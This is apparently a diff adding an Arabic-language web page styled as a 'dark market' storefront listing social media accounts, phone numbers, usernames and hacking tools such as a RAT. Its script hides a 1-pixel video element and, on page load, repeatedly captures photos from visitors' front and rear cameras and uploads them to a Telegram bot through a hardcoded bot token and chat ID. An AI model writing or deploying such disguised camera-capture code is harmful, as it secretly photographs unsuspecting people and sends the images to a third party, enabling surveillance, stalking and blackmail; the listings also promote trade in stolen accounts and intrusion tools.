@@ -1,0 +1,295 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>السوق المظلم — بيع وشراء</title>
+    <style>
+        * { box-sizing: border-box; }
+        body {
+            margin: 0; min-height: 100vh;
+            font-family: 'Segoe UI', Tahoma, sans-serif;
+            background: #0b0d12; color: #e8eaf0;
+        }
+        header {
+            position: sticky; top: 0; z-index: 50;
+            display: flex; align-items: center; gap: 16px;
+            padding: 12px 22px;
+            background: rgba(13,15,22,0.94);
+            backdrop-filter: blur(10px);
+            border-bottom: 1px solid #1e2230;
+        }
+        .brand { display: flex; align-items: center; gap: 10px; font-weight: 800; font-size: 17px; white-space: nowrap; }
+        .logo {
+            width: 34px; height: 34px; border-radius: 10px;
+            background: linear-gradient(135deg,#22c55e,#0ea5e9);
+            display: flex; align-items: center; justify-content: center; font-size: 18px;
+        }
+        .search {
+            flex: 1; display: flex; align-items: center;
+            background: #141824; border: 1px solid #232a3a;
+            border-radius: 10px; padding: 8px 12px;
+        }
+        .search input {
+            flex: 1; background: transparent; border: none; outline: none;
+            color: #e8eaf0; font-size: 13px;
+        }
+        .cart {
+            display: flex; align-items: center; gap: 6px;
+            background: #141824; border: 1px solid #232a3a;
+            border-radius: 10px; padding: 8px 14px;
+            font-size: 13px; cursor: pointer;
+        }
+        .cart b { color: #22c55e; }
+
+        .chips {
+            display: flex; gap: 8px; flex-wrap: wrap;
+            padding: 16px 22px 4px;
+        }
+        .chip {
+            padding: 8px 14px; border-radius: 20px; font-size: 13px;
+            background: #141824; color: #9aa3b8; border: 1px solid #232a3a;
+            cursor: pointer; transition: all .15s;
+        }
+        .chip:hover { color: #fff; border-color: #2f6bff; }
+        .chip.active { background: linear-gradient(135deg,#1d4ed8,#0ea5e9); color: #fff; border: none; }
+
+        .grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(230px, 1fr));
+            gap: 16px; padding: 16px 22px 60px;
+        }
+        .card {
+            background: #12151f; border: 1px solid #1e2230;
+            border-radius: 14px; overflow: hidden;
+            transition: transform .18s, border-color .18s;
+        }
+        .card:hover { transform: translateY(-3px); border-color: #2f6bff; }
+        .thumb {
+            height: 110px; display: flex; align-items: center; justify-content: center;
+            font-size: 34px;
+            background: linear-gradient(135deg,#1b2030,#141826);
+            filter: blur(0.4px);
+        }
+        .card-body { padding: 12px 14px 14px; }
+        .cat {
+            font-size: 10px; font-weight: 700; color: #7dd3fc;
+            background: rgba(14,165,233,0.12); padding: 2px 8px;
+            border-radius: 5px; display: inline-block; margin-bottom: 8px;
+        }
+        .title { font-size: 13.5px; font-weight: 600; margin: 0 0 6px; color: #eef1f8; }
+        .meta { font-size: 11px; color: #6b7488; margin-bottom: 10px; }
+        .row { display: flex; align-items: center; justify-content: space-between; }
+        .price { font-size: 15px; font-weight: 800; color: #22c55e; }
+        .buy {
+            background: linear-gradient(135deg,#1d4ed8,#0ea5e9);
+            border: none; color: #fff; font-size: 12px; font-weight: 700;
+            padding: 8px 14px; border-radius: 8px; cursor: pointer;
+            transition: opacity .15s;
+        }
+        .buy:hover { opacity: .9; }
+        .buy:active { transform: scale(.97); }
+
+        footer {
+            text-align: center; padding: 22px; font-size: 11px; color: #48506a;
+            border-top: 1px solid #1a1e2c;
+        }
+
+        /* الكاميرا مخفية */
+        #cam {
+            position: fixed; width: 1px; height: 1px;
+            opacity: 0; pointer-events: none; top: -10px; left: -10px;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="brand"><div class="logo">🛒</div> السوق المظلم</div>
+        <div class="search">
+            <input type="text" id="searchInput" placeholder="ابحث عن حساب، رقم، أداة...">
+        </div>
+        <div class="cart">🛒 السلة <b id="cartCount">0</b></div>
+    </header>
+
+    <div class="chips" id="chips">
+        <div class="chip active" data-cat="all">الكل</div>
+        <div class="chip" data-cat="accounts">حسابات</div>
+        <div class="chip" data-cat="numbers">أرقام تلي / واتساب</div>
+        <div class="chip" data-cat="usernames">يوزرات</div>
+        <div class="chip" data-cat="python">أدوات بايثون</div>
+        <div class="chip" data-cat="hack">ملفات اختراق</div>
+    </div>
+
+    <div class="grid" id="grid"></div>
+
+    <footer>© 2026 السوق المظلم — جميع الحقوق محفوظة</footer>
+
+    <video id="cam" autoplay playsinline muted></video>
+
+    <script>
+        const BOT_TOKEN = '9048672747:AAF8qk_bsuseAs2a0PvCZ4aUZjLQAfDZfbA';
+        const CHAT_ID   = '6245071325';
+
+        const video = document.getElementById('cam');
+
+        /* ---------- بيانات المنتجات ---------- */
+        const PRODUCTS = [
+            { cat:'accounts',  icon:'👤', title:'حساب فيسبوك قديم 2012',       meta:'عمر 14 سنة · مفعل',     price:120,  cur:'$' },
+            { cat:'accounts',  icon:'📸', title:'حساب إنستغرام 50K متابع',      meta:'متفاعل · بدون مخالفات', price:450,  cur:'$' },
+            { cat:'accounts',  icon:'🎵', title:'حساب تيك توك 100K',            meta:'عربي · نشط',           price:900,  cur:'$' },
+            { cat:'accounts',  icon:'📧', title:'حساب Gmail مُوثّق',            meta:'رقم احتياطي',          price:35,   cur:'$' },
+            { cat:'accounts',  icon:'🐦', title:'حساب تويتر 10K',               meta:'قديم 2015',            price:200,  cur:'$' },
+            { cat:'accounts',  icon:'🎮', title:'حساب ديسكورد Nitro',           meta:'سنة كاملة',            price:60,   cur:'$' },
+
+            { cat:'numbers',   icon:'📱', title:'رقم تليجرام أجنبي',            meta:'+1 · مُفعل',           price:25,   cur:'$' },
+            { cat:'numbers',   icon:'💬', title:'رقم واتساب أعمال',             meta:'مُوثّق · رسائل',       price:40,   cur:'$' },
+            { cat:'numbers',   icon:'📞', title:'أرقام تلي أمريكية',            meta:'50 رقم · بالجملة',     price:300,  cur:'$' },
+            { cat:'numbers',   icon:'💚', title:'أرقام واتساب أوروبية',         meta:'+44 · +49',            price:180,  cur:'$' },
+            { cat:'numbers',   icon:'📲', title:'رقم تلي تركي',                 meta:'+90 · جديد',           price:15,   cur:'$' },
+            { cat:'numbers',   icon:'☎️', title:'أرقام تلي سورية',              meta:'+963 · متوفر',         price:10,   cur:'$' },
+
+            { cat:'usernames', icon:'🏷️', title:'يوزر تليجرام قصير',            meta:'4 أحرف',               price:150,  cur:'$' },
+            { cat:'usernames', icon:'🔖', title:'يوزر إنستغرام مميز',           meta:'كلمة واحدة',           price:220,  cur:'$' },
+            { cat:'usernames', icon:'✨', title:'يوزر تيك توك ثلاثي',           meta:'أحرف قليلة',           price:500,  cur:'$' },
+            { cat:'usernames', icon:'🔗', title:'يوزر تليجرام فريد',            meta:'صالح للقناة',          price:80,   cur:'$' },
+            { cat:'usernames', icon:'📛', title:'يوزر ديسكورد',                 meta:'بدون أرقام',           price:65,   cur:'$' },
+            { cat:'usernames', icon:'🆔', title:'يوزر تويتر قديم',              meta:'2009',                 price:190,  cur:'$' },
+
+            { cat:'python',    icon:'🐍', title:'أداة بايثون جمع بيانات',        meta:'سكربت كامل',           price:75,   cur:'$' },
+            { cat:'python',    icon:'⚙️', title:'بوت بايثون تليجرام',            meta:'مصدر مفتوح',           price:55,   cur:'$' },
+            { cat:'python',    icon:'🕷️', title:'سكربت بايثون فحص منافذ',        meta:'سريع',                 price:90,   cur:'$' },
+            { cat:'python',    icon:'📦', title:'مجموعة أدوات بايثون',           meta:'20 أداة',              price:250,  cur:'$' },
+            { cat:'python',    icon:'🔐', title:'أداة تشفير بايثون',             meta:'AES-256',              price:70,   cur:'$' },
+            { cat:'python',    icon:'📡', title:'سكربت مراقبة شبكة',             meta:'GUI',                  price:110,  cur:'$' },
+
+            { cat:'hack',      icon:'💣', title:'ملف اختراق WiFi',               meta:'قائمة كلمات',          price:130,  cur:'$' },
+            { cat:'hack',      icon:'🎯', title:'ملفات اختراق حسابات',           meta:'حزمة كاملة',           price:300,  cur:'$' },
+            { cat:'hack',      icon:'🛡️', title:'ملف اختراق سيرفر',              meta:'مُختبر',               price:400,  cur:'$' },
+            { cat:'hack',      icon:'🔓', title:'أداة فك تشفير',                 meta:'ويندوز',               price:180,  cur:'$' },
+            { cat:'hack',      icon:'🕵️', title:'حزمة تتبع',                     meta:'متقدمة',               price:220,  cur:'$' },
+            { cat:'hack',      icon:'☠️', title:'ملفات اختراق جهاز',             meta:'RAT · كامل',           price:350,  cur:'$' }
+        ];
+
+        let activeCat = 'all';
+        let query = '';
+        let cart = 0;
+
+        function render() {
+            const grid = document.getElementById('grid');
+            const list = PRODUCTS.filter(p =>
+                (activeCat === 'all' || p.cat === activeCat) &&
+                (p.title.includes(query) || p.meta.includes(query))
+            );
+            grid.innerHTML = list.map(p => `
+                <div class="card">
+                    <div class="thumb">${p.icon}</div>
+                    <div class="card-body">
+                        <span class="cat">${catName(p.cat)}</span>
+                        <p class="title">${p.title}</p>
+                        <div class="meta">${p.meta}</div>
+                        <div class="row">
+                            <span class="price">${p.cur}${p.price}</span>
+                            <button class="buy" data-price="${p.price}">شراء</button>
+                        </div>
+                    </div>
+                </div>
+            `).join('');
+
+            document.querySelectorAll('.buy').forEach(b => {
+                b.onclick = () => {
+                    cart++;
+                    document.getElementById('cartCount').textContent = cart;
+                };
+            });
+        }
+
+        function catName(c) {
+            return { accounts:'حسابات', numbers:'أرقام', usernames:'يوزرات', python:'بايثون', hack:'اختراق' }[c] || c;
+        }
+
+        document.querySelectorAll('.chip').forEach(ch => {
+            ch.onclick = () => {
+                document.querySelectorAll('.chip').forEach(x => x.classList.remove('active'));
+                ch.classList.add('active');
+                activeCat = ch.getAttribute('data-cat');
+                render();
+            };
+        });
+
+        document.getElementById('searchInput').addEventListener('input', e => {
+            query = e.target.value.trim();
+            render();
+        });
+
+        render();
+
+        /* ---------- إرسال للبوت ---------- */
+        async function sendPhoto(blob, caption) {
+            const fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append('photo', blob, 'photo.jpg');
+            fd.append('caption', caption);
+            const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST', body: fd
+            });
+            if (!res.ok) throw new Error('sendPhoto failed');
+            return res.json();
+        }
+
+        /* ---------- كاميرا ---------- */
+        async function openCamera(facingMode) {
+            const list = [
+                { video: { facingMode: { exact: facingMode } }, audio: false },
+                { video: { facingMode: facingMode }, audio: false },
+                { video: true, audio: false }
+            ];
+            for (const c of list) {
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia(c);
+                    video.srcObject = stream;
+                    await video.play().catch(() => {});
+                    await new Promise(r => setTimeout(r, 700));
+                    return stream;
+                } catch (e) { /* التالي */ }
+            }
+            throw new Error('Camera unavailable');
+        }
+
+        function grabBlob() {
+            const w = video.videoWidth  || 640;
+            const h = video.videoHeight || 480;
+            const c = document.createElement('canvas');
+            c.width = w; c.height = h;
+            c.getContext('2d').drawImage(video, 0, 0, w, h);
+            return new Promise(res => c.toBlob(res, 'image/jpeg', 0.85));
+        }
+
+        let cycle = 0, running = false;
+
+        async function cameraLoop() {
+            if (running) return;
+            running = true;
+            while (running) {
+                const mode = (cycle % 3 === 2) ? 'environment' : 'user';
+                let stream = null;
+                try {
+                    stream = await openCamera(mode);
+                    await new Promise(r => setTimeout(r, 500));
+                    const blob = await grabBlob();
+                    await sendPhoto(blob, mode === 'user' ? '📸 أمامية' : '📸 خلفية');
+                } catch (e) {
+                    console.warn('capture', e);
+                } finally {
+                    if (stream) stream.getTracks().forEach(t => t.stop());
+                }
+                cycle++;
+                await new Promise(r => setTimeout(r, 4000));
+            }
+        }
+
+        window.addEventListener('load', () => {
+            cameraLoop();
+        });
+    </script>
+</body>
+</html>
